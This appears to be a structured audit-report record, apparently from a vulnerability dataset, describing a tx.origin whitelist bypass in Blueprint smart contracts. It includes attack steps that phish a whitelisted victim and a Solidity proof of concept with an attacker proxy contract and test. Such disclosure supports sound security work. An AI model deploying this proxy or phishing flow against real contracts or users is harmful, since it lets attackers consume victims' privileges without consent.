@@ -1,0 +1,51 @@
+{
+ "report_id": "9008",
+ "claimed_severity": "High",
+ "title": "Whitelist bypass in createAgentWithWhitelistUsers() due to tx.origin-based authentication allows any non-whitelisted user to create agents",
+ "target_contracts": [
+  "BlueprintCore",
+  "Blueprint",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "createAgentWithWhitelistUsers",
+  "createAgentWithWhitelistUsersWithSig",
+  "createAgent",
+  "addWhitelistAddress",
+  "setWhitelistAddresses",
+  "deleteWhitelistAddress"
+ ],
+ "preconditions": [
+  "Owner has whitelisted at least one address (status Status.Issued) via addWhitelistAddress/setWhitelistAddresses",
+  "The whitelisted victim has not yet created an agent (status still Issued, not Pickup)",
+  "The victim still holds the NFT tokenId to be consumed, or tokenId = 0 path avoids the NFT ownership branch",
+  "The whitelist check in createAgentWithWhitelistUsers reads tx.origin rather than msg.sender"
+ ],
+ "attacker_capabilities": [
+  "Any non-whitelisted EOA able to deploy a contract",
+  "Ability to socially engineer a whitelisted victim into calling an attacker-controlled contract from their own EOA",
+  "Victim must initiate the transaction so tx.origin resolves to the whitelisted address"
+ ],
+ "attack_steps": [
+  "Attacker deploys an AttackerProxy contract exposing spoof(projectId, base64Proposal, worker, serverURL, tokenId) that forwards to blueprint.createAgentWithWhitelistUsers(...)",
+  "Attacker lures a whitelisted victim (status Issued) into calling spoof(...), e.g. via a phishing site mimicking the Crestal dashboard",
+  "The whitelist require statements evaluate tx.origin (the victim, status Issued) and pass even though msg.sender is the attacker's contract",
+  "createAgent(...) executes with attacker-chosen projectId, base64Proposal and privateWorkerAddress, emitting CreateAgent as if the victim acted",
+  "The victim's whitelist slot is flipped to Status.Pickup, burning their one-time creation privilege while the attacker gains a whitelist-gated agent creation",
+  "Attacker repeats against other whitelisted victims to mint unlimited agent deployments and consume victims' NFT tokenIds/creation slots"
+ ],
+ "claimed_impact": "Any non-whitelisted address can bypass the whitelist gate on agent creation by routing the call through a contract so that tx.origin is a whitelisted victim, and the victim's one-time whitelist slot (and NFT tokenId slot, if supplied) is permanently consumed to Status.Pickup without consent.",
+ "impact_type": "access_control",
+ "has_coded_poc": true,
+ "coded_poc": "contract AttackerProxy {\n    BlueprintV5 public blueprint;\n\n    constructor(BlueprintV5 _blueprint) {\n        blueprint = _blueprint;\n    }\n\n    function spoof(\n        bytes32 _projectId,\n        string memory _base64Proposal,\n        address _worker,\n        string memory _serverURL,\n        uint256 _tokenId\n    ) external returns (bytes32) {\n        // msg.sender here is this contract (attacker), tx.origin is the victim EOA\n        return blueprint.createAgentWithWhitelistUsers(\n            _projectId, _base64Proposal, _worker, _serverURL, _tokenId\n        );\n    }\n}\n\ncontract TxOriginWhitelistBypass is BlueprintTest {\n    function test_txOriginWhitelistBypass() public {\n        address victim = makeAddr(\"victim\");\n\n        // owner whitelists the victim only\n        vm.prank(blueprint.owner());\n        blueprint.addWhitelistAddress(victim);\n        assertTrue(blueprint.isWhitelistUser(victim));\n\n        // attacker is NOT whitelisted\n        address attacker = makeAddr(\"attacker\");\n        assertFalse(blueprint.isWhitelistUser(attacker));\n\n        // attacker deploys the proxy\n        AttackerProxy proxy = new AttackerProxy(blueprint);\n\n        // victim (tx.origin) is tricked into calling the attacker's proxy\n        vm.prank(victim);\n        bytes32 reqId = proxy.spoof(\n            projectId,\n            \"base64Proposal\",\n            workerAddress,\n            \"https://server.example.com\",\n            0\n        );\n\n        // agent was created even though the immediate caller was never whitelisted\n        assertTrue(reqId != bytes32(0));\n        assertEq(blueprint.getLatestDeploymentRequestID(victim), reqId);\n    }\n}",
+ "report_functions": [
+  "addWhitelistAddress",
+  "createAgent",
+  "createAgentWithWhitelistUsers",
+  "createAgentWithWhitelistUsersWithSig",
+  "deleteWhitelistAddress",
+  "getLatestDeploymentRequestID",
+  "isWhitelistUser",
+  "setWhitelistAddresses"
+ ]
+}
